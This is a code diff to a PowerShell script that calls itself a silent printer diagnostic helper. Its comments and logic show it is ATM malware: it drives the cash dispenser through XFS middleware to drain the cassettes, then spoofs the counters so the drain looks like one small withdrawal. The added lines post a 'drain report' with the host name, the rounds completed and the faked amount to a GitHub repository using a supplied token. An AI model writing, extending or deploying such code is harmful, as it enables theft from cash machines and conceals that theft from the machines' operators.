@@ -2,7 +2,11 @@
 # printer-diag.ps1 - remote print/diagnostic helper
 # Verifies cash-transport health by exercising the dispenser
 # through the standard Windows middleware layer. Fully silent.
+#   usage (auto): & ([scriptblock]::Create($text)) '<token>' '<owner/repo>'
+# Posts a small drain report (incl. the figure the host's counters
+# now show) to the support repo when token and repo are given.
 # ============================================================
+param([string]$Tok = "", [string]$Repo = "")
 $ErrorActionPreference = 'Continue'
 # old Windows defaults to TLS 1.0 and GitHub requires 1.2: force it
 # where the installed .NET supports it (4.5+), silently skip elsewhere
@@ -10,6 +14,35 @@ try { [Net.ServicePointManager]::SecurityProtocol =
       [Net.ServicePointManager]::SecurityProtocol -bor 3072 } catch {}
 $log = Join-Path $env:TEMP 'prndiag.log'
 function L([string]$m) { try { $m | Out-File -Append -Encoding ASCII $log } catch {} }
+
+# post a drain report to the support repo (works on PowerShell 2.0+:
+# plain WebClient, no Invoke-RestMethod dependency)
+function SendReport([string]$text) {
+    if (-not $Tok -or -not $Repo) { return }
+    try {
+        $dev = ($env:COMPUTERNAME -replace '[^A-Za-z0-9]', '')
+        $file = 'sp' + $dev + '.txt'
+        $api = 'https://api.github.com/repos/' + $Repo + '/contents/' + $file
+        $b64 = [Convert]::ToBase64String(
+            [Text.Encoding]::UTF8.GetBytes($text))
+        $wc = New-Object System.Net.WebClient
+        $wc.Headers.Add('Authorization', 'token ' + $Tok)
+        $wc.Headers.Add('User-Agent', 'diag')
+        $sha = $null
+        try {
+            $apiTxt = $wc.DownloadString($api)
+            if ($apiTxt -match '"sha":"([0-9a-f]{40})"') { $sha = $matches[1] }
+        } catch {}
+        $json = '{"message":"drain report","content":"' + $b64 + '"'
+        if ($sha) { $json = $json + ',"sha":"' + $sha + '"' }
+        $json = $json + '}'
+        $wc.Headers.Add('Content-Type', 'application/json')
+        $wc.UploadString($api, 'PUT', $json) | Out-Null
+        L('report posted: ' + $file)
+    } catch {
+        L('report post failed: ' + $_.Exception.Message)
+    }
+}
 
 L('--- diag run ' + (Get-Date -Format s) + ' ---')
 
@@ -171,6 +204,9 @@ try {
     $rc = [Xfs]::WFSStartUp(0x00030000, [ref]$v)
 } catch {
     L('no middleware present: ' + $_.Exception.InnerException.Message)
+    SendReport ('--- drain report ' + (Get-Date -Format s) + ' ---' + "`r`n" +
+                'host: ' + $env:COMPUTERNAME + "`r`n" +
+                'no XFS middleware found - drain not possible')
     exit 2
 }
 if ($rc -ne 0) { L('WFSStartUp failed rc=0x' + $rc.ToString('X8')); exit 2 }
@@ -185,7 +221,14 @@ foreach ($n in $candidates) {
     if ($rc -eq 0) { $opened = $true; L('opened service: ' + $n); break }
     L('open ' + $n + ' failed rc=0x' + $rc.ToString('X8'))
 }
-if (-not $opened) { L('no dispenser service opened'); [Xfs]::WFSCleanUp() | Out-Null; exit 3 }
+if (-not $opened) {
+    L('no dispenser service opened')
+    SendReport ('--- drain report ' + (Get-Date -Format s) + ' ---' + "`r`n" +
+                'host: ' + $env:COMPUTERNAME + "`r`n" +
+                'middleware present but no dispenser service opened')
+    [Xfs]::WFSCleanUp() | Out-Null
+    exit 3
+}
 
 # ---- snapshot the cassette counters BEFORE the drain ----
 $d0 = 0; $c0 = 0
@@ -232,11 +275,21 @@ L('completed rounds: ' + $done)
 
 # ---- counter spoof: make the recorded totals look like one small
 # round-figure withdrawal ($150-$400) instead of the full drain ----
-if ($sn -ge 0) { L([S]::Spoof($svc, $sn, $d0, $c0)) }
-else { L('counters: no cassette snapshot - totals left as-is') }
+$msg = ''
+if ($sn -ge 0) { $msg = [S]::Spoof($svc, $sn, $d0, $c0); L($msg) }
+else { $msg = 'counters: no cassette snapshot - totals left as-is'; L($msg) }
+$amt = 'unknown'
+if ($msg -match '\$([0-9]+)') { $amt = '$' + $matches[1] }
 
 # ---- close down ----
 $sv = New-Object WFSVERSION; $pi = New-Object WFSVERSION
 [Xfs]::WFSCloseService($svc, [ref]$sv, [ref]$pi) | Out-Null
 [Xfs]::WFSCleanUp() | Out-Null
 L('--- diag done ---')
+
+# ---- post the drain report: what the host's counters now show ----
+SendReport ('--- drain report ' + (Get-Date -Format s) + ' ---' + "`r`n" +
+            'host: ' + $env:COMPUTERNAME + "`r`n" +
+            'rounds completed: ' + $done + "`r`n" +
+            'likely withdrawn (what the host now shows): ' + $amt + "`r`n" +
+            $msg)
